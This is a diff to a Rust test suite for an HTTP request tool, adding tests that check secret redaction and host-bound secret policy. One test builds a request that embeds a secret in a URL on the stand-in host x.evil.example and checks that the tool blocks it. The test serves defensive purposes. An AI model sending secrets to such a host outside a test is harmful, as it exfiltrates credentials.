@@ -25217,6 +25217,21 @@ fn bound_secret_yaml_multiline_key_with_variable_and_missing_content_type_blocks
             "",
             "literal-yaml-missing-ctype-password-999",
         ),
+        (
+            "yaml-text-plain-content-type",
+            "Content-Type: text/plain\n",
+            "literal-yaml-text-plain-password-999",
+        ),
+        (
+            "yaml-empty-content-type",
+            "Content-Type: \n",
+            "literal-yaml-empty-ctype-password-999",
+        ),
+        (
+            "yaml-duplicate-content-type",
+            "Content-Type: application/json\nContent-Type: application/yaml\n",
+            "literal-yaml-duplicate-ctype-password-999",
+        ),
     ] {
         let dir = TestDir::new(label);
         dir.write("suzi.toml", "[secrets.hosts]\napi = [\"127.0.0.1\"]\n");
@@ -25310,6 +25325,58 @@ fn oauth_transport_error_redacts_mixed_url_literal_fragments() {
     assert!(error.contains("OAuth token request failed"), "{error}");
     assert!(!error.contains("abc"), "{error}");
     assert!(!error.contains("secret77"), "{error}");
+}
+
+#[test]
+fn main_url_query_key_suffix_with_base_variable_redacts_literal_value() {
+    let dir = TestDir::new("policy-main-url-query-key-suffix");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\napi = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "base.http",
+        "@base = https://api.example.test\nGET {{base}}/?{{secret:api}}foo=literal-query-value-999\n",
+    );
+    let secret = "secretvalue-71";
+    let out = suzi_with_env(
+        dir.path(),
+        &["run", "base.http", "--dry-run", "--json"],
+        &[("SUZI_SECRET_API", secret)],
+    );
+    assert_eq!(out.status.code(), Some(0), "stderr: {}", stderr(&out));
+    let doc = json(&out);
+    let url = doc["results"][0]["url"].as_str().unwrap_or("");
+    assert!(url.contains("***"), "{url}");
+    assert!(!url.contains("literal-query-value-999"), "{url}");
+    assert!(!stdout(&out).contains("literal-query-value-999"));
+}
+
+#[test]
+fn plain_variable_probe_text_does_not_join_mixed_url_literal() {
+    let dir = TestDir::new("policy-plain-probe-glued");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\napi = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "base.http",
+        "@prefix = user-\nGET https://x.evil.example/{{prefix}}literal{{secret:api}}\n",
+    );
+    let secret = "secretvalue-71";
+    for dry in [true, false] {
+        let mut args = vec!["run", "base.http", "--json"];
+        if dry {
+            args.insert(2, "--dry-run");
+        }
+        let out = suzi_with_env(dir.path(), &args, &[("SUZI_SECRET_API", secret)]);
+        assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+        let doc = json(&out);
+        let url = doc["results"][0]["url"].as_str().unwrap_or("");
+        assert!(url.contains("user-***"), "{url}");
+        assert!(!url.contains("literal"), "{url}");
+        assert!(!stdout(&out).contains("xliteral"));
+    }
 }
 
 #[test]
